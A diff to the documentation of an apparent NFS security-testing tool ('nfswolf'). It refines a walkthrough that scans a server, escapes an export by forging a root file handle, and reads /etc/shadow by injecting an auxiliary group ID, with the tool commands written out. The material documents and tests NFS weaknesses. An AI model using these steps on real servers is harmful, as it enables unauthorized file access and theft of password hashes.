@@ -207,7 +207,9 @@ sequenceDiagram
     NFS-->>A: fsid, fileid_type (ext4 fingerprint)
     Note over A: Construct handle: same fsid, inode=2
     A->>NFS: GETATTR(constructed root handle)
-    NFS-->>A: attrs of / (escape confirmed)
+    NFS-->>A: attrs of / (a directory)
+    A->>NFS: LOOKUP ".." (constructed root handle)
+    NFS-->>A: same directory (escape confirmed)
     A->>NFS: READDIRPLUS(root handle)
     NFS-->>A: bin/ etc/ home/ srv/ ...
 
@@ -228,9 +230,9 @@ Step by step:
 
 1. **Scan** (`nfswolf scan 10.0.0.5`): Portmapper DUMP reveals NFSv3 on port 2049 and mountd on a high port. EXPORT shows `/srv/nfs/public` exported to everyone with AUTH_SYS.
 
-2. **Mount** (`nfswolf shell 10.0.0.5:/srv/nfs/public`): MOUNT MNT returns the seed handle. The server reports `auth_flavors=[1]` (AUTH_SYS only). Root squash is in effect (the default), so uid=0 is mapped to nobody.
+2. **Mount** (`nfswolf shell 10.0.0.5:/srv/nfs/public --uid 0 --gid 0`): MOUNT MNT returns the seed handle. The server reports `auth_flavors=[1]` (AUTH_SYS only). Root squash is in effect (the default), so uid=0 is mapped to nobody.
 
-3. **Escape** (`escape-root` in the shell): nfswolf fingerprints the handle as ext4 (fileid_type 0x01), extracts the fsid, and constructs a handle with inode 2 (ext4 root). GETATTR confirms the handle resolves. READDIRPLUS on the root handle lists the real `/` directory.
+3. **Escape** (`escape-root` in the shell): nfswolf fingerprints the handle as ext4 (fileid_type 0x01), extracts the fsid, and constructs a handle with inode 2 (ext4 root). GETATTR confirms the handle resolves to a directory, and a LOOKUP of `..` that returns the same directory confirms it is the filesystem root. READDIRPLUS on the root handle lists the real `/` directory.
 
 4. **Escalate** (`cat /etc/shadow`): LOOKUP `/etc/shadow` fails with `NFS3ERR_ACCES`, but the failure response leaks `post_op_attr` showing the file is owned by `uid=0, gid=42` ([F-5.6](info-disclosure/F-5.6-metadata-on-access-denial.md)). The attacker retries with `gid=42` in the auxiliary group list ([F-1.3](identity/F-1.3-auxiliary-group-injection.md)). The READ succeeds and returns the shadow file contents.
 
